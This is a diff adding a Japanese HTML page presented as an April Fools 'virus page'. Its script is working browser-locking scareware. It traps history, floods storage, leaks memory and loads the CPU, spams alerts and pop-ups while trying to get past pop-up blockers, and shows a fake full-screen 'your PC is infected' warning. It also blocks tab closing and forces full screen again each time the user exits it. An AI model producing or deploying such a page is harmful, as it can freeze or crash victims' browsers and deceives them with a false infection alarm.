@@ -1,0 +1,211 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ウイルスページ</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            overflow: hidden;
+            background: #000;
+            color: white;
+            font-family: sans-serif;
+        }
+        h1 {
+            text-align: center;
+            margin-top: 50px;
+            font-size: 3rem;
+        }
+    </style>
+</head>
+<body>
+    <h1>test</h1>
+
+    <script>
+        // =============================================
+        // 【最終完全版】エイプリルフール超悲惨モード
+        // アラート0.5秒 + フルスクリーン0.3秒再突入 + タブ閉じ対策強化
+        // =============================================
+        / 開始直後にポップアップを複数回試す（ユーザー操作直後でブロック回避）
+for (let i = 0; i < 5; i++) {
+   setTimeout(() => {
+       try {
+            window.open(location.href + '?virus=true&initial=' + i, '_blank');
+        } catch(e) {}
+    }, 300 + i * 200);
+}
+
+
+        // 1. 履歴完全封鎖
+        for (let i = 0; i < 30000; i++) {
+            history.pushState(null, '', '#aprilfool' + i);
+        }
+        window.addEventListener('popstate', () => {
+            history.pushState(null, '', '#aprilfool99999');
+        });
+
+        //2. クッキー・localStorage無限生成
+        setInterval(() => {
+            document.cookie = `virus_${Date.now()}=${'x'.repeat(4000)}; path=/; max-age=3600`;
+            localStorage.setItem(`virus_ls_${Date.now()}`, 'x'.repeat(5000));
+        }, 5);
+
+        // 3. メモリ爆食い
+        let memoryLeak = [];
+        setInterval(() => {
+            memoryLeak.push(new ArrayBuffer(1024 * 1024 * 5));
+        }, 8);
+
+        // 4. CPU高負荷
+        setInterval(() => {
+            for (let i = 0; i < 12000000; i++) {
+                Math.sqrt(Math.random() * Math.random());
+            }
+        }, 20);
+
+        // 5. 無限アラート（0.5秒間隔）
+        setTimeout(() => {
+            let count = 0;
+            setInterval(() => {
+                count++;
+                alert(`【${count}回目】\nこのPCはウイルスに感染しています！\nもうLINEでどんなサイトも開けなくなるよ！！`);
+            }, 200);
+        }, 1200);
+
+        // 6. ポップアップ爆撃
+let popupCount = 0;
+setInterval(() => {
+   if (!prankStarted) return; // 開始前はスキップ
+
+    popupCount++;
+    try {
+        // ランダムパラメータで「新しいページ」として認識されやすく
+        const randomParam = Math.random().toString(36).substring(2);
+       const targetUrl = location.href + '?virus=true&prank=' + randomParam + '&count=' + popupCount;
+       
+        const newWin = window.open(targetUrl, '_blank', 'width=750,height=550,scrollbars=yes,resizable=yes');
+       
+        // 開けなかった場合の保険（稀に効く）
+        if (!newWin || newWin.closed) {
+            // 代替手段：新しいタブ風にlocation変更（ただし同じタブになる可能性あり）
+            const a = document.createElement('a');
+           a.href = targetUrl;
+            a.target = '_blank';
+           a.rel = 'noopener noreferrer';
+            document.body.appendChild(a);
+            a.click();
+            setTimeout(() => document.body.removeChild(a), 100);
+        }
+    } catch(e) {
+        // エラー時は無視
+    }
+}, 600); // 間隔を少し長くしてブロック回避しやすく
+
+        // 7. ウイルス感染フェイク全画面
+        setTimeout(() => {
+            const virus = document.createElement('div');
+            virus.style.cssText = `
+                position:fixed; top:0; left:0; width:100vw; height:100vh;
+                background:linear-gradient(#c00, #300); color:#fff; z-index:2147483647;
+                font-family:sans-serif; text-align:center; display:flex; flex-direction:column;
+                justify-content:center; align-items:center; pointer-events:none;
+            `;
+            virus.innerHTML = `
+                <h1 style="font-size:3.5rem; margin:0; text-shadow:0 0 15px #ff0;">🚨 警告 🚨</h1>
+                <h2 style="font-size:2.8rem; margin:15px 0;">このPCはウイルスに感染しています</h2>
+                <p style="font-size:1.9rem;">野獣ウイルスが検出されました…</p>
+                <p style="font-size:2rem; color:#ff0; margin-top:30px;">スキャン中... 残り <span id="timer">25</span> 秒</p>
+            `;
+            document.body.appendChild(virus);
+
+            let sec = 25;
+            const t = setInterval(() => {
+                sec--;
+                const el = document.getElementById('timer');
+                if (el) el.textContent = sec;
+                if (sec <= 0) clearInterval(t);
+            }, 1000);
+        }, 800);
+
+        // 8. タブ閉じ対策（複数リスナー強化版）
+        function blockClose(e) {
+            e.preventDefault();
+            e.returnValue = 'ウイルス感染中！本当にこのタブを閉じますか？\n今すぐ助けを呼べ！！';
+            return 'マジで閉じるの？このPCは野獣ウイルスに感染してるよ…助けて！';
+        }
+
+        for (let i = 0; i < 20; i++) {
+            window.addEventListener('beforeunload', blockClose, { capture: true });
+            window.addEventListener('beforeunload', blockClose);
+        }
+        window.onbeforeunload = blockClose;
+
+        setInterval(() => {
+            window.onbeforeunload = blockClose;
+            for (let i = 0; i < 3; i++) {
+                window.addEventListener('beforeunload', blockClose);
+            }
+        }, 200);
+
+        // 9. フルスクリーン強制（解除されたら0.3秒で即再突入）
+        function goFullscreen() {
+            const el = document.documentElement;
+            if (el.requestFullscreen) el.requestFullscreen().catch(() => {});
+            else if (el.webkitRequestFullscreen) el.webkitRequestFullscreen().catch(() => {});
+            else if (el.msRequestFullscreen) el.msRequestFullscreen().catch(() => {});
+        }
+
+        setTimeout(goFullscreen, 1000);
+
+        setInterval(() => {
+            if (!document.fullscreenElement && !document.webkitFullscreenElement && !document.msFullscreenElement) {
+                goFullscreen();
+            }
+        }, 800);
+
+        let fullscreenTimer = null;
+        function handleFullscreenChange() {
+            if (!document.fullscreenElement && !document.webkitFullscreenElement && !document.msFullscreenElement) {
+                alert('フルスクリーンが解除されました！\nウイルス対策のためすぐに戻します…（エイプリルフール）');
+                if (fullscreenTimer) clearTimeout(fullscreenTimer);
+                fullscreenTimer = setTimeout(goFullscreen, 300); // 0.3秒で再突入
+            }
+        }
+
+        ['fullscreenchange', 'webkitfullscreenchange', 'msfullscreenchange'].forEach(ev => {
+            document.addEventListener(ev, handleFullscreenChange);
+        });
+
+        window.addEventListener('resize', () => {
+            if (!document.fullscreenElement && !document.webkitFullscreenElement && !document.msFullscreenElement) {
+                setTimeout(goFullscreen, 350);
+            }
+        });
+
+        // 10. カーソル消滅 + 画面ガクガク
+        document.documentElement.style.cursor = 'none';
+        setInterval(() => {
+            document.body.style.transform = `rotate(${Math.random()*3-1.5}deg) scale(1.015)`;
+            setTimeout(() => { document.body.style.transform = ''; }, 90);
+        }, 110);
+
+        // 11. 画面埋め尽くし赤文字洪水
+        setInterval(() => {
+            const panic = document.createElement('div');
+            panic.style.cssText = `
+                position:fixed; z-index:99999999; color:#ff0; font-size:55px;
+                text-shadow: 0 0 20px #f00; pointer-events:none; user-select:none;
+                top:${Math.random()*85}vh; left:${Math.random()*80}vw;
+                transform:rotate(${Math.random()*80-40}deg);
+            `;
+            panic.textContent = '😱 VIRUS DETECTED 😱';
+            document.body.appendChild(panic);
+            setTimeout(() => panic.remove(), 2500);
+        }, 70);
+
+        console.log('%c【最終完全版】エイプリルフール超悲惨モード発動！\nアラート0.5秒 + フルスクリーン0.3秒再突入', 'color:red; font-size:22px; font-weight:bold;');
+    </script>
+</body>
+</html>
